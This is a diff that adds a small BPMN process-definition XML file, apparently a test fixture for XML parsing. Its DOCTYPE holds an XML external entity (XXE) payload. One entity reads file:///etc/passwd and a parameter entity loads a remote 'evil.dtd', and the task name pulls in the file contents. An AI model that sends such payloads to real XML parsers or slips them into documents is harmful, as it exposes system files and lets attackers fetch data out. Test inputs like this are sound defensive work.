@@ -1,0 +1,11 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE definitions [
+  <!ENTITY secret SYSTEM "file:///etc/passwd">
+  <!ENTITY % remote SYSTEM "http://example.com/evil.dtd">
+  %remote;
+]>
+<bpmn:definitions xmlns:bpmn="http://www.omg.org/spec/BPMN/20100524/MODEL" id="Defs" targetNamespace="http://example.com">
+  <bpmn:process id="Process_1">
+    <bpmn:task id="Task_1" name="&secret;" />
+  </bpmn:process>
+</bpmn:definitions>
